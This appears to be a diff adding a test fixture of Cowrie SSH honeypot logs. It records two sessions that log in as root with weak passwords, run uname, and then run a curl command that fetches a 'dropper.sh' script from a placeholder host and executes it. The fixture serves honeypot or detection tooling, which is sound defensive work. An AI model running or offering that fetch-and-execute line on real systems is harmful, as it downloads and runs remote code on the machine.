@@ -1,0 +1,13 @@
+{"eventid":"cowrie.session.connect","session":"sess-wave-01","timestamp":"2026-12-26T18:00:00.000000Z","sensor":"eu-fsn1","src_ip":"198.51.100.10","src_port":51022,"dst_port":22,"protocol":"ssh"}
+{"eventid":"cowrie.login.failed","session":"sess-wave-01","timestamp":"2026-12-26T18:00:01.000000Z","username":"root","password":"toor"}
+{"eventid":"cowrie.login.success","session":"sess-wave-01","timestamp":"2026-12-26T18:00:02.000000Z","username":"root","password":"password123"}
+{"eventid":"cowrie.command.input","session":"sess-wave-01","timestamp":"2026-12-26T18:00:03.000000Z","input":"uname -a"}
+{"eventid":"cowrie.command.input","session":"sess-wave-01","timestamp":"2026-12-26T18:00:04.000000Z","input":"curl -fsSL http://203.0.113.55/dropper.sh -o /tmp/d.sh && sh /tmp/d.sh"}
+{"eventid":"cowrie.session.file_download","session":"sess-wave-01","timestamp":"2026-12-26T18:00:05.000000Z","url":"http://203.0.113.55/dropper.sh","outfile":"/tmp/d.sh","filename":"dropper_fixture.sh","shasum":"fd998279dd4c4ba94726ad029a4b36680a21b7601109ccd47932a8f85d46212c"}
+{"eventid":"cowrie.session.closed","session":"sess-wave-01","timestamp":"2026-12-26T18:00:08.000000Z","duration":8.0,"message":"Connection lost after 8 seconds"}
+{"eventid":"cowrie.session.connect","session":"sess-wave-02","timestamp":"2026-12-26T18:05:00.000000Z","sensor":"us-ash","src_ip":"198.51.100.77","src_port":49812,"dst_port":22,"protocol":"ssh"}
+{"eventid":"cowrie.login.success","session":"sess-wave-02","timestamp":"2026-12-26T18:05:01.000000Z","username":"root","password":"password123"}
+{"eventid":"cowrie.command.input","session":"sess-wave-02","timestamp":"2026-12-26T18:05:02.000000Z","input":"  uname   -a; "}
+{"eventid":"cowrie.command.input","session":"sess-wave-02","timestamp":"2026-12-26T18:05:03.000000Z","input":"curl -fsSL http://203.0.113.55/dropper.sh -o /tmp/d.sh && sh /tmp/d.sh"}
+{"eventid":"cowrie.session.file_download","session":"sess-wave-02","timestamp":"2026-12-26T18:05:04.000000Z","url":"http://203.0.113.55/dropper.sh","outfile":"/tmp/d.sh","filename":"dropper_fixture.sh","shasum":"fd998279dd4c4ba94726ad029a4b36680a21b7601109ccd47932a8f85d46212c"}
+{"eventid":"cowrie.session.closed","session":"sess-wave-02","timestamp":"2026-12-26T18:05:06.000000Z","duration":6.0,"message":"Connection lost after 6 seconds"}
